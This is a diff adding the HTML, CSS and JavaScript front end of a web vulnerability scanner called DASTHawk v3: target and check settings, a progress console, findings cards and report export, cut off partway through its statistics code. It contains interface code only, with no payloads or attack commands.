@@ -1,0 +1,571 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>DASTHawk v3 — Accurate DAST Scanner</title>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@300;400;500;700&family=Syne:wght@700;800&display=swap" rel="stylesheet">
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+:root{
+  --bg0:#060810;--bg1:#0b0f1c;--bg2:#101525;--bg3:#161e30;--bg4:#1c2640;
+  --line:#1f2d4a;--line2:#2a3d60;
+  --txt:#cdd6f4;--txt2:#7f8fb8;--txt3:#4a567a;
+  --acc:#00d4ff;--acc-dim:rgba(0,212,255,0.08);
+  --green:#00ff88;--red:#ff3d5a;--orange:#ff8c00;--purple:#b06dff;--yellow:#f5d800;
+  --c-sqli:#ff3d5a;--c-xss:#ff8c00;--c-ssrf:#f5d800;--c-idor:#b06dff;--c-logic:#00ff88;--c-headers:#00d4ff;
+}
+html,body{height:100%;overflow:hidden;font-family:'JetBrains Mono',monospace;background:var(--bg0);color:var(--txt);font-size:12px}
+::-webkit-scrollbar{width:3px}::-webkit-scrollbar-track{background:transparent}::-webkit-scrollbar-thumb{background:var(--line2);border-radius:2px}
+body::after{content:'';position:fixed;inset:0;background-image:linear-gradient(var(--line) 1px,transparent 1px),linear-gradient(90deg,var(--line) 1px,transparent 1px);background-size:40px 40px;opacity:0.14;pointer-events:none;z-index:0}
+#app{position:relative;z-index:1;display:grid;grid-template-rows:52px 1fr;grid-template-columns:290px 1fr;height:100vh}
+
+/* Header */
+.hdr{grid-column:1/-1;display:flex;align-items:center;gap:14px;background:var(--bg1);border-bottom:1px solid var(--line);padding:0 20px;position:relative}
+.hdr::after{content:'';position:absolute;bottom:0;left:0;right:0;height:1px;background:linear-gradient(90deg,transparent,var(--acc),transparent);opacity:0.25}
+.logo{font-family:'Syne',sans-serif;font-size:18px;font-weight:800;color:#fff}
+.logo span{color:var(--acc)}
+.logo-dot{display:inline-block;width:6px;height:6px;background:var(--red);border-radius:50%;margin:0 2px;box-shadow:0 0 6px var(--red);animation:pdot 2s ease-in-out infinite;vertical-align:middle}
+@keyframes pdot{0%,100%{opacity:1}50%{opacity:0.4}}
+.hdr-v{font-size:9px;color:var(--acc);border:1px solid rgba(0,212,255,0.3);padding:2px 7px;border-radius:2px;letter-spacing:2px}
+.hdr-sep{width:1px;height:20px;background:var(--line2)}
+.hdr-status{display:flex;align-items:center;gap:6px;font-size:10px;color:var(--txt2)}
+.led{width:6px;height:6px;border-radius:50%;background:var(--txt3);transition:all 0.3s}
+.led.active{background:var(--green);box-shadow:0 0 8px var(--green);animation:pled 1s ease-in-out infinite}
+.led.done{background:var(--acc);box-shadow:0 0 6px var(--acc)}
+@keyframes pled{0%,100%{opacity:1}50%{opacity:0.3}}
+.hdr-right{margin-left:auto;display:flex;align-items:center;gap:20px}
+.hstat{text-align:center}
+.hstat-n{font-size:17px;font-weight:700;font-family:'Syne',sans-serif;line-height:1}
+.hstat-l{font-size:9px;color:var(--txt3);letter-spacing:1px;margin-top:1px}
+.hstat.red .hstat-n{color:var(--red)}
+.hstat.grn .hstat-n{color:var(--green)}
+.hstat.acc .hstat-n{color:var(--acc)}
+.hdr-clock{font-size:10px;color:var(--txt3);letter-spacing:1px;border-left:1px solid var(--line2);padding-left:16px}
+
+/* Sidebar */
+.sidebar{background:var(--bg1);border-right:1px solid var(--line);display:flex;flex-direction:column;overflow-y:auto}
+.sb-sec{border-bottom:1px solid var(--line);padding:14px 16px}
+.sb-lbl{font-size:9px;letter-spacing:2px;font-weight:700;color:var(--txt3);text-transform:uppercase;margin-bottom:10px;display:flex;align-items:center;gap:6px}
+.sb-lbl::before{content:'';display:inline-block;width:3px;height:3px;background:var(--acc);border-radius:50%}
+.url-box{display:flex;background:var(--bg3);border:1px solid var(--line2);border-radius:4px;overflow:hidden;transition:border-color 0.2s;margin-bottom:10px}
+.url-box:focus-within{border-color:var(--acc)}
+.url-box input{flex:1;background:transparent;border:none;outline:none;color:var(--txt);font-family:'JetBrains Mono',monospace;font-size:11px;padding:8px 10px}
+.url-box input::placeholder{color:var(--txt3)}
+.frow{display:grid;grid-template-columns:1fr 1fr;gap:6px;margin-bottom:6px}
+.fw{display:flex;flex-direction:column;gap:3px}
+.fw label{font-size:9px;color:var(--txt3);letter-spacing:1px}
+.fw select{background:var(--bg3);border:1px solid var(--line2);color:var(--txt);padding:5px 7px;border-radius:3px;font-family:'JetBrains Mono',monospace;font-size:10px;outline:none;appearance:none;cursor:pointer;background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='10' height='6'%3E%3Cpath d='M0 0l5 6 5-6z' fill='%234a567a'/%3E%3C/svg%3E");background-repeat:no-repeat;background-position:right 7px center;padding-right:22px}
+.fw select:focus{border-color:var(--acc)}
+.checks-grid{display:grid;grid-template-columns:1fr 1fr;gap:5px}
+.ci{position:relative;display:flex;align-items:center;gap:6px;padding:6px 8px;border:1px solid var(--line);border-radius:3px;cursor:pointer;transition:all 0.15s;font-size:10px;color:var(--txt2);user-select:none}
+.ci:hover{border-color:var(--line2);background:var(--bg3)}
+.ci input{position:absolute;opacity:0;width:0;height:0}
+.ci.on{background:var(--bg3);color:var(--txt)}
+.ci-box{width:12px;height:12px;border:1px solid var(--line2);border-radius:2px;flex-shrink:0;display:flex;align-items:center;justify-content:center;font-size:8px;transition:all 0.15s}
+.ci.on .ci-box{background:var(--acc);border-color:var(--acc);color:#000}
+.ci-stripe{position:absolute;left:0;top:0;bottom:0;width:2px;border-radius:3px 0 0 3px;opacity:0;transition:opacity 0.15s}
+.ci.on .ci-stripe{opacity:1}
+.ring-area{display:flex;align-items:center;gap:14px;padding:10px 16px;border-bottom:1px solid var(--line)}
+.ring-wrap{position:relative;width:52px;height:52px;flex-shrink:0}
+.ring-svg{transform:rotate(-90deg)}
+.ring-bg{fill:none;stroke:var(--bg3);stroke-width:5}
+.ring-fill{fill:none;stroke-width:5;stroke-linecap:round;transition:stroke-dasharray 0.5s ease}
+.ring-ctr{position:absolute;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center}
+.ring-n{font-size:16px;font-weight:700;font-family:'Syne',sans-serif;line-height:1}
+.ring-l{font-size:8px;color:var(--txt3);letter-spacing:1px}
+.ring-legend{display:grid;grid-template-columns:1fr 1fr;gap:4px 10px;flex:1}
+.leg-item{display:flex;align-items:center;gap:5px;font-size:10px;color:var(--txt2)}
+.leg-dot{width:6px;height:6px;border-radius:50%;flex-shrink:0}
+.leg-cnt{margin-left:auto;font-weight:700;font-family:'Syne',sans-serif}
+.scan-btn{display:flex;align-items:center;justify-content:center;gap:8px;width:100%;padding:10px;background:var(--acc);color:#000;border:none;border-radius:4px;font-family:'JetBrains Mono',monospace;font-size:11px;font-weight:700;letter-spacing:1px;cursor:pointer;transition:all 0.2s;margin-bottom:6px;position:relative;overflow:hidden}
+.scan-btn::before{content:'';position:absolute;top:0;left:-100%;width:100%;height:100%;background:linear-gradient(90deg,transparent,rgba(255,255,255,0.15),transparent);transition:left 0.4s}
+.scan-btn:hover:not(:disabled)::before{left:100%}
+.scan-btn:hover:not(:disabled){background:#00eeff;transform:translateY(-1px);box-shadow:0 4px 20px rgba(0,212,255,0.3)}
+.scan-btn:disabled{opacity:0.35;cursor:not-allowed}
+.arow{display:grid;grid-template-columns:1fr 1fr;gap:6px}
+.gbtn{display:flex;align-items:center;justify-content:center;gap:5px;padding:7px;background:transparent;border:1px solid var(--line2);color:var(--txt2);border-radius:3px;font-family:'JetBrains Mono',monospace;font-size:10px;cursor:pointer;transition:all 0.15s;white-space:nowrap}
+.gbtn:hover{border-color:var(--txt2);color:var(--txt);background:var(--bg3)}
+.gbtn:disabled{opacity:0.35;cursor:not-allowed}
+.gbtn svg{width:11px;height:11px;flex-shrink:0}
+
+/* Main */
+.content{display:flex;flex-direction:column;overflow:hidden;background:var(--bg0)}
+.prog-track{height:3px;background:var(--bg3);flex-shrink:0}
+.prog-fill{height:100%;background:linear-gradient(90deg,var(--acc),var(--purple));width:0%;transition:width 0.4s cubic-bezier(0.4,0,0.2,1);position:relative}
+.prog-fill.act::after{content:'';position:absolute;right:-1px;top:-1px;width:6px;height:5px;background:var(--acc);border-radius:50%;box-shadow:0 0 8px var(--acc)}
+.prog-bar{display:flex;align-items:center;justify-content:space-between;padding:6px 16px;border-bottom:1px solid var(--line);background:var(--bg1);flex-shrink:0}
+.prog-lbl{font-size:10px;color:var(--txt2)}
+.prog-lbl em{color:var(--acc);font-style:normal}
+.prog-pct{font-size:11px;font-weight:700;font-family:'Syne',sans-serif}
+.tabs{display:flex;border-bottom:1px solid var(--line);background:var(--bg1);padding:0 16px;flex-shrink:0}
+.tab{padding:9px 16px;font-size:10px;letter-spacing:1px;font-weight:500;color:var(--txt3);cursor:pointer;border-bottom:2px solid transparent;transition:all 0.15s;display:flex;align-items:center;gap:6px;user-select:none}
+.tab:hover{color:var(--txt2)}
+.tab.active{color:var(--acc);border-bottom-color:var(--acc)}
+.tbadge{background:var(--red);color:#fff;border-radius:8px;padding:1px 5px;font-size:9px;display:none}
+.tbadge.show{display:inline-block}
+.pane-wrap{flex:1;overflow:hidden;position:relative}
+.tab-pane{position:absolute;inset:0;overflow-y:auto;display:none}
+.tab-pane.active{display:block}
+
+/* Console */
+.act-bar{display:flex;align-items:center;gap:8px;padding:7px 16px;background:rgba(0,212,255,0.04);border-bottom:1px solid var(--line);font-size:10px;color:var(--txt2);flex-shrink:0;min-height:30px}
+.spinner{width:8px;height:8px;border:1.5px solid var(--acc);border-top-color:transparent;border-radius:50%;animation:spin 0.6s linear infinite;flex-shrink:0;display:none}
+.spinner.show{display:block}
+@keyframes spin{to{transform:rotate(360deg)}}
+.act-txt{font-size:10px;flex:1;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.act-txt.idle{color:var(--txt3)}
+.act-txt.running{color:var(--acc)}
+.console-body{padding:10px 16px;font-family:'JetBrains Mono',monospace}
+.log-row{display:grid;grid-template-columns:62px 42px 1fr;gap:8px;padding:2px 0;border-bottom:1px solid rgba(31,45,74,0.35);font-size:11px;line-height:1.7;align-items:baseline}
+.log-row:last-child{border:none}
+.log-ts{color:var(--txt3);font-size:10px}
+.log-lvl{font-size:9px;font-weight:700;letter-spacing:0.5px;text-align:center;padding:1px 0;border-radius:2px}
+.lvl-info{color:var(--acc);background:rgba(0,212,255,0.08)}
+.lvl-ok{color:var(--green);background:rgba(0,255,136,0.07)}
+.lvl-vuln{color:var(--red);background:rgba(255,61,90,0.12);animation:fv 0.4s ease}
+.lvl-warn{color:var(--orange);background:rgba(255,140,0,0.1)}
+@keyframes fv{0%{background:rgba(255,61,90,0.4)}100%{background:rgba(255,61,90,0.12)}}
+.log-msg{color:var(--txt2);word-break:break-all;font-size:11px}
+.log-msg.v{color:var(--txt)}
+.empty-state{display:flex;flex-direction:column;align-items:center;justify-content:center;height:260px;color:var(--txt3);gap:12px}
+.empty-state svg{opacity:0.15;width:40px;height:40px}
+.empty-state p{font-size:10px;letter-spacing:1px}
+
+/* Findings */
+.find-pane{padding:12px 16px}
+.ftbar{display:flex;align-items:center;gap:7px;margin-bottom:12px;flex-wrap:wrap}
+.fpill{padding:4px 10px;border:1px solid var(--line2);border-radius:12px;font-size:10px;cursor:pointer;transition:all 0.15s;color:var(--txt2);background:transparent;font-family:'JetBrains Mono',monospace}
+.fpill:hover{border-color:var(--txt2);color:var(--txt)}
+.fpill.active{border-color:var(--acc);color:var(--acc);background:rgba(0,212,255,0.07)}
+.fsep{width:1px;height:16px;background:var(--line2)}
+.fc{border:1px solid var(--line);border-radius:4px;margin-bottom:8px;overflow:hidden;background:var(--bg1);transition:border-color 0.15s;animation:fi 0.2s ease}
+@keyframes fi{from{opacity:0;transform:translateY(4px)}to{opacity:1;transform:none}}
+.fc:hover{border-color:var(--line2)}
+.fc-head{display:grid;grid-template-columns:3px 68px 1fr auto 18px;align-items:center;gap:10px;padding:10px 12px 10px 0;cursor:pointer}
+.fc-stripe{width:3px;align-self:stretch}
+.fc-sev{font-size:9px;font-weight:700;letter-spacing:1px;padding:3px 0;text-align:center;border-radius:2px}
+.sev-critical{background:rgba(255,61,90,0.15);color:var(--red);border:1px solid rgba(255,61,90,0.3)}
+.sev-high{background:rgba(255,140,0,0.12);color:var(--orange);border:1px solid rgba(255,140,0,0.25)}
+.sev-medium{background:rgba(176,109,255,0.12);color:var(--purple);border:1px solid rgba(176,109,255,0.25)}
+.sev-low{background:rgba(0,255,136,0.07);color:var(--green);border:1px solid rgba(0,255,136,0.2)}
+.fc-info{min-width:0}
+.fc-name{font-size:12px;font-weight:500;color:var(--txt);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.fc-url{font-size:10px;color:var(--txt3);white-space:nowrap;overflow:hidden;text-overflow:ellipsis;margin-top:1px}
+.fc-cwe{font-size:10px;color:var(--txt3);text-align:right;flex-shrink:0}
+.fc-arr{color:var(--txt3);font-size:10px;transition:transform 0.2s;flex-shrink:0}
+.fc-arr.open{transform:rotate(180deg)}
+.fc-body{display:none;padding:0 12px 12px;border-top:1px solid var(--line)}
+.fc-body.open{display:block}
+.fc-grid{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-top:10px}
+.fc-field{background:var(--bg3);border-radius:3px;padding:8px 10px}
+.fc-field.full{grid-column:1/-1}
+.ffl{font-size:9px;color:var(--txt3);letter-spacing:1px;margin-bottom:4px;font-weight:700}
+.ffv{font-size:11px;color:var(--txt2);word-break:break-all;line-height:1.5}
+.ffv.acc{color:var(--acc)}
+.ffv.warn{color:var(--orange)}
+.ffv.grn{color:var(--green)}
+.payload-box{font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--yellow);background:var(--bg0);border:1px solid rgba(245,216,0,0.2);border-radius:3px;padding:6px 8px;word-break:break-all;margin-top:4px}
+/* Verify button */
+.verify-btn{display:inline-flex;align-items:center;gap:5px;margin-top:10px;padding:6px 12px;background:transparent;border:1px solid var(--acc);color:var(--acc);border-radius:3px;font-family:'JetBrains Mono',monospace;font-size:10px;cursor:pointer;transition:all 0.15s;letter-spacing:0.5px}
+.verify-btn:hover{background:var(--acc-dim)}
+.verify-panel{margin-top:10px;background:var(--bg0);border:1px solid var(--line);border-radius:3px;padding:12px;display:none}
+.verify-panel.open{display:block}
+.verify-title{font-size:10px;color:var(--acc);letter-spacing:1px;margin-bottom:8px;font-weight:700}
+.verify-steps{font-size:11px;color:var(--txt2);line-height:1.8}
+.verify-steps .step-n{color:var(--acc);font-weight:700;margin-right:4px}
+.verify-cmd{background:var(--bg3);border:1px solid var(--line2);border-radius:3px;padding:6px 10px;font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--yellow);margin:6px 0;word-break:break-all;position:relative}
+.copy-cmd{position:absolute;right:6px;top:5px;background:var(--bg4);border:1px solid var(--line2);color:var(--txt2);font-family:'JetBrains Mono',monospace;font-size:9px;padding:2px 6px;border-radius:2px;cursor:pointer}
+.copy-cmd:hover{color:var(--txt)}
+.verify-note{font-size:10px;color:var(--txt3);margin-top:6px;line-height:1.6;border-left:2px solid var(--line2);padding-left:8px}
+
+/* Report */
+.rep-pane{padding:16px}
+.rep-actions{display:flex;gap:8px;margin-bottom:14px;flex-wrap:wrap}
+.rep-btn{display:flex;align-items:center;gap:6px;padding:8px 14px;background:var(--bg3);border:1px solid var(--line2);color:var(--txt2);border-radius:3px;font-family:'JetBrains Mono',monospace;font-size:10px;cursor:pointer;transition:all 0.15s}
+.rep-btn:hover{border-color:var(--acc);color:var(--acc)}
+.rep-btn.primary{background:var(--acc);color:#000;border-color:var(--acc);font-weight:700}
+.rep-btn.primary:hover{background:#00eeff}
+.rep-btn svg{width:12px;height:12px;flex-shrink:0}
+.rep-out{background:var(--bg1);border:1px solid var(--line);border-radius:4px;padding:16px;font-family:'JetBrains Mono',monospace;font-size:11px;line-height:1.8;color:var(--txt2);white-space:pre-wrap;min-height:400px}
+</style>
+</head>
+<body>
+<div id="app">
+
+  <!-- Header -->
+  <header class="hdr">
+    <div class="logo">DAST<span class="logo-dot"></span><span>HAWK</span></div>
+    <div class="hdr-v">v3</div>
+    <div class="hdr-sep"></div>
+    <div class="hdr-status"><div class="led" id="led"></div><span id="statusTxt">READY</span></div>
+    <div class="hdr-right">
+      <div class="hstat red"><div class="hstat-n" id="stat-crit">0</div><div class="hstat-l">CRITICAL</div></div>
+      <div class="hstat acc"><div class="hstat-n" id="stat-total">0</div><div class="hstat-l">FINDINGS</div></div>
+      <div class="hstat grn"><div class="hstat-n" id="stat-reqs">0</div><div class="hstat-l">REQUESTS</div></div>
+      <div class="hdr-clock" id="clock">--:--:--</div>
+    </div>
+  </header>
+
+  <!-- Sidebar -->
+  <aside class="sidebar">
+    <div class="sb-sec">
+      <div class="sb-lbl">Target</div>
+      <div class="url-box"><input type="url" id="targetUrl" placeholder="http://target.example.com" value="http://testphp.vulnweb.com" spellcheck="false"></div>
+      <div class="frow">
+        <div class="fw"><label>DEPTH</label><select id="depth"><option value="1">1 — shallow</option><option value="2" selected>2 — normal</option><option value="3">3 — deep</option></select></div>
+        <div class="fw"><label>MAX PAGES</label><select id="maxPages"><option value="10">10</option><option value="20" selected>20</option><option value="50">50</option></select></div>
+      </div>
+      <div class="fw" style="margin-bottom:6px"><label>RATE</label>
+        <select id="rate"><option value="slow">slow — stealth</option><option value="medium" selected>medium</option><option value="fast">fast — aggressive</option></select>
+      </div>
+    </div>
+
+    <div class="sb-sec">
+      <div class="sb-lbl">Checks</div>
+      <div class="checks-grid">
+        <label class="ci on" id="lbl-sqli" onclick="toggleChk('sqli')"><div class="ci-stripe" style="background:var(--c-sqli)"></div><input type="checkbox" id="chk-sqli" checked><div class="ci-box">✓</div><span>SQLi</span></label>
+        <label class="ci on" id="lbl-xss"  onclick="toggleChk('xss')"><div class="ci-stripe" style="background:var(--c-xss)"></div><input type="checkbox" id="chk-xss"  checked><div class="ci-box">✓</div><span>XSS</span></label>
+        <label class="ci on" id="lbl-ssrf" onclick="toggleChk('ssrf')"><div class="ci-stripe" style="background:var(--c-ssrf)"></div><input type="checkbox" id="chk-ssrf" checked><div class="ci-box">✓</div><span>SSRF</span></label>
+        <label class="ci on" id="lbl-idor" onclick="toggleChk('idor')"><div class="ci-stripe" style="background:var(--c-idor)"></div><input type="checkbox" id="chk-idor" checked><div class="ci-box">✓</div><span>IDOR</span></label>
+        <label class="ci on" id="lbl-logic" onclick="toggleChk('logic')"><div class="ci-stripe" style="background:var(--c-logic)"></div><input type="checkbox" id="chk-logic" checked><div class="ci-box">✓</div><span>Logic</span></label>
+        <label class="ci on" id="lbl-headers" onclick="toggleChk('headers')"><div class="ci-stripe" style="background:var(--c-headers)"></div><input type="checkbox" id="chk-headers" checked><div class="ci-box">✓</div><span>Headers</span></label>
+      </div>
+    </div>
+
+    <div class="ring-area">
+      <div class="ring-wrap">
+        <svg class="ring-svg" width="52" height="52" viewBox="0 0 52 52"><circle class="ring-bg" cx="26" cy="26" r="21"/><circle class="ring-fill" id="ringFill" cx="26" cy="26" r="21" stroke="var(--acc)" stroke-dasharray="0 132"/></svg>
+        <div class="ring-ctr"><div class="ring-n" id="ringN">0</div><div class="ring-l">TOTAL</div></div>
+      </div>
+      <div class="ring-legend">
+        <div class="leg-item"><div class="leg-dot" style="background:var(--red)"></div>Critical<span class="leg-cnt" id="lc" style="color:var(--red)">0</span></div>
+        <div class="leg-item"><div class="leg-dot" style="background:var(--orange)"></div>High<span class="leg-cnt" id="lh" style="color:var(--orange)">0</span></div>
+        <div class="leg-item"><div class="leg-dot" style="background:var(--purple)"></div>Medium<span class="leg-cnt" id="lm" style="color:var(--purple)">0</span></div>
+        <div class="leg-item"><div class="leg-dot" style="background:var(--green)"></div>Low<span class="leg-cnt" id="ll" style="color:var(--green)">0</span></div>
+      </div>
+    </div>
+
+    <div class="sb-sec" style="flex:1">
+      <button class="scan-btn" id="scanBtn" onclick="startScan()">
+        <svg width="12" height="12" viewBox="0 0 12 12" fill="none"><path d="M2 6a4 4 0 1 0 8 0 4 4 0 0 0-8 0zm3-1.5L8 6l-3 1.5V4.5z" fill="currentColor"/></svg>
+        START SCAN
+      </button>
+      <div class="arow">
+        <button class="gbtn" id="stopBtn" onclick="stopScan()" disabled>
+          <svg viewBox="0 0 12 12" fill="none"><rect x="2" y="2" width="8" height="8" rx="1" fill="currentColor"/></svg>STOP
+        </button>
+        <button class="gbtn" onclick="clearAll()">
+          <svg viewBox="0 0 12 12" fill="none"><path d="M2 2l8 8M10 2L2 10" stroke="currentColor" stroke-width="1.5" stroke-linecap="round"/></svg>CLEAR
+        </button>
+        <button class="gbtn" onclick="exportJSON()">
+          <svg viewBox="0 0 12 12" fill="none"><path d="M6 1v7M3 5l3 3 3-3M2 10h8" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/></svg>JSON
+        </button>
+        <button class="gbtn" onclick="switchTab('report',null)">
+          <svg viewBox="0 0 12 12" fill="none"><path d="M2 2h8v8H2zM4 5h4M4 7h2" stroke="currentColor" stroke-width="1.2" stroke-linecap="round"/></svg>REPORT
+        </button>
+      </div>
+    </div>
+  </aside>
+
+  <!-- Main -->
+  <main class="content">
+    <div class="prog-track"><div class="prog-fill" id="pFill"></div></div>
+    <div class="prog-bar">
+      <div class="prog-lbl" id="pLbl"><em>——</em> Ready — enter target and start scan</div>
+      <div class="prog-pct" id="pPct">0%</div>
+    </div>
+    <div class="tabs">
+      <div class="tab active" onclick="switchTab('log',this)">
+        <svg width="11" height="11" viewBox="0 0 11 11" fill="none"><path d="M1 2h9M1 5h6M1 8h4" stroke="currentColor" stroke-width="1.2" stroke-linecap="round"/></svg>CONSOLE
+      </div>
+      <div class="tab" onclick="switchTab('findings',this)">
+        <svg width="11" height="11" viewBox="0 0 11 11" fill="none"><circle cx="5.5" cy="5.5" r="4" stroke="currentColor" stroke-width="1.2"/><path d="M5.5 3.5v2.5l1.5 1" stroke="currentColor" stroke-width="1.2" stroke-linecap="round"/></svg>FINDINGS<span class="tbadge" id="tbadge">0</span>
+      </div>
+      <div class="tab" onclick="switchTab('report',this)">
+        <svg width="11" height="11" viewBox="0 0 11 11" fill="none"><path d="M2 1h7v9H2zM4 4h3M4 6h2" stroke="currentColor" stroke-width="1.2" stroke-linecap="round"/></svg>REPORT
+      </div>
+    </div>
+
+    <div class="pane-wrap">
+      <!-- Console -->
+      <div class="tab-pane active" id="tab-log">
+        <div class="act-bar"><div class="spinner" id="spinner"></div><span class="act-txt idle" id="actTxt">No active scan</span></div>
+        <div class="console-body" id="conLines">
+          <div class="empty-state"><svg viewBox="0 0 36 36" fill="none"><rect x="3" y="6" width="30" height="24" rx="2" stroke="currentColor" stroke-width="1.5"/><path d="M9 13l4 4-4 4M17 21h7" stroke="currentColor" stroke-width="1.5" stroke-linecap="round"/></svg><p>CONSOLE OUTPUT APPEARS HERE</p></div>
+        </div>
+      </div>
+
+      <!-- Findings -->
+      <div class="tab-pane" id="tab-findings">
+        <div class="find-pane">
+          <div class="ftbar" id="ftbar" style="display:none">
+            <button class="fpill active" onclick="filt('all',this)">ALL</button>
+            <div class="fsep"></div>
+            <button class="fpill" onclick="filt('critical',this)" style="color:var(--red)">CRITICAL</button>
+            <button class="fpill" onclick="filt('high',this)" style="color:var(--orange)">HIGH</button>
+            <button class="fpill" onclick="filt('medium',this)" style="color:var(--purple)">MEDIUM</button>
+            <button class="fpill" onclick="filt('low',this)" style="color:var(--green)">LOW</button>
+          </div>
+          <div id="fcont">
+            <div class="empty-state" id="fempty"><svg viewBox="0 0 48 48" fill="none"><circle cx="24" cy="24" r="20" stroke="currentColor" stroke-width="1.5"/><path d="M24 16v9M24 30v1" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg><p>NO CONFIRMED VULNERABILITIES YET</p></div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Report -->
+      <div class="tab-pane" id="tab-report">
+        <div class="rep-pane">
+          <div class="rep-actions">
+            <button class="rep-btn primary" onclick="genReport()"><svg viewBox="0 0 12 12" fill="none"><path d="M6 1l1.5 3 3.5.5-2.5 2.5.5 3.5L6 9l-3 1.5.5-3.5L1 4.5 4.5 4z" stroke="currentColor" stroke-width="1.2" stroke-linejoin="round"/></svg>GENERATE REPORT</button>
+            <button class="rep-btn" onclick="copyRep()"><svg viewBox="0 0 12 12" fill="none"><rect x="4" y="4" width="7" height="7" rx="1" stroke="currentColor" stroke-width="1.2"/><path d="M4 4V2a1 1 0 0 0-1-1H2" stroke="currentColor" stroke-width="1.2" stroke-linecap="round"/></svg>COPY</button>
+            <button class="rep-btn" onclick="dlRep()"><svg viewBox="0 0 12 12" fill="none"><path d="M6 1v7M3 5l3 3 3-3M2 10h8" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/></svg>DOWNLOAD .TXT</button>
+          </div>
+          <div class="rep-out" id="repOut">// Run a scan first, then click GENERATE REPORT.</div>
+        </div>
+      </div>
+    </div>
+  </main>
+</div>
+
+<script>
+// ── State ──
+let findings=[], reqCount=0, scanId=null, es=null, scanning=false, logReady=false, cardN=0, activeFilter='all';
+
+// ── Clock ──
+setInterval(()=>{const n=new Date(),p=v=>v.toString().padStart(2,'0');document.getElementById('clock').textContent=`${p(n.getHours())}:${p(n.getMinutes())}:${p(n.getSeconds())}`},1000);
+
+// ── Checks toggle ──
+function toggleChk(id){const i=document.getElementById('chk-'+id);i.checked=!i.checked;document.getElementById('lbl-'+id).classList.toggle('on',i.checked)}
+
+// ── Scan ──
+async function startScan(){
+  const url=document.getElementById('targetUrl').value.trim();
+  if(!url){alert('Enter target URL');return;}
+  clearAll(false); scanning=true; setBtns(true); setStatus('active','SCANNING');
+  log('info',`Target: ${url}`);
+  const checks=['sqli','xss','ssrf','idor','logic','headers'].filter(c=>document.getElementById('chk-'+c).checked);
+  const r=await fetch('/api/scan/start',{method:'POST',headers:{'Content-Type':'application/json'},
+    body:JSON.stringify({url,checks,depth:document.getElementById('depth').value,rate:document.getElementById('rate').value,max_pages:document.getElementById('maxPages').value})});
+  const d=await r.json();
+  if(d.error){alert(d.error);setBtns(false);setStatus('','READY');return;}
+  scanId=d.scan_id;
+  es=new EventSource(`/api/scan/stream/${scanId}`);
+  es.onmessage=ev=>{
+    const m=JSON.parse(ev.data);
+    if(m.type==='ping')return;
+    if(m.type==='log'){log(m.level,m.message);}
+    if(m.type==='progress'){
+      document.getElementById('pFill').style.width=m.pct+'%';
+      document.getElementById('pFill').className='prog-fill'+(m.pct>0&&m.pct<100?' act':'');
+      document.getElementById('pPct').textContent=m.pct+'%';
+      document.getElementById('pLbl').innerHTML=`<em>${m.pct}%</em> ${esc(m.label||'')}`;
+      document.getElementById('actTxt').textContent=m.label||'';
+      document.getElementById('actTxt').className='act-txt running';
+      reqCount++;updateStats();
+    }
+    if(m.type==='finding'){findings.push(m.finding);addCard(m.finding);updateStats();}
+    if(m.type==='done'){reqCount=m.req_count||reqCount;updateStats();finishScan();}
+  };
+  es.onerror=()=>{if(scanning)finishScan();};
+}
+function stopScan(){if(es)es.close();log('warn','Stopped by user.');finishScan();}
+function finishScan(){
+  scanning=false;if(es){es.close();es=null;}
+  setBtns(false);setStatus('done','COMPLETE');
+  document.getElementById('pFill').className='prog-fill';
+  document.getElementById('pLbl').innerHTML=`<em>Done</em> — ${findings.length} confirmed findings, ${reqCount} requests`;
+  document.getElementById('spinner').classList.remove('show');
+  document.getElementById('actTxt').textContent=`Scan complete — ${findings.length} findings`;
+  document.getElementById('actTxt').className='act-txt idle';
+  log('info',`Scan complete — ${findings.length} confirmed vulnerabilities, ${reqCount} requests`);
+}
+function setBtns(a){document.getElementById('scanBtn').disabled=a;document.getElementById('stopBtn').disabled=!a;document.getElementById('spinner').classList.toggle('show',a);}
+function setStatus(state,txt){const l=document.getElementById('led');l.className='led'+(state==='active'?' active':state==='done'?' done':'');document.getElementById('statusTxt').textContent=txt;}
+
+// ── Log ──
+function log(lvl,msg){
+  const el=document.getElementById('conLines');
+  if(!logReady){el.innerHTML='';logReady=true;}
+  const n=new Date(),p=v=>v.toString().padStart(2,'0');
+  const ts=`${p(n.getHours())}:${p(n.getMinutes())}:${p(n.getSeconds())}`;
+  const lm={info:'lvl-info',ok:'lvl-ok',vuln:'lvl-vuln',warn:'lvl-warn'};
+  const ln={info:'INFO',ok:'OK',vuln:'VULN',warn:'WARN'};
+  const d=document.createElement('div');d.className='log-row';
+  d.innerHTML=`<span class="log-ts">${ts}</span><span class="log-lvl ${lm[lvl]||'lvl-info'}">${ln[lvl]||'INFO'}</span><span class="log-msg${lvl==='vuln'?' v':''}">${esc(msg)}</span>`;
+  el.appendChild(d);el.parentElement.scrollTop=el.parentElement.scrollHeight;
+}
+
+// ── Stats ──
+function updateStats(){
+  const c=findings.filter(f=>f.severity==='critical').length;
+  const h=findings.filter(f=>f.severity==='high').length;
+  const m=findings.filter(f=>f.severity==='medium').length;
+  const l=findings.filter(f=>f.severity==='low').length;
+  const t=findings.length;
+  document.getElementById('stat-total').textContent=t;
+  document.getElementById('stat-crit').textContent=c;
+  document.getElementById('stat-reqs').textContent=reqCount;
+  document.getElementById('ringN').textContent=t;
+  document.getElementById('lc').textContent=c;
+  document.getElementById('lh').textContent=h;
+  document.getElementById('lm').textContent=m;
+  document.getElementById('ll').textContent=l;
+  const b=document.getElementById('tbadge');b.textContent=t;b.classList.toggle('show',t>0);
+  const ring=document.getElementById('ringFill');
+  const fill=t>0?Math.min(132,132*(Math.min(t,20)/20)):0;
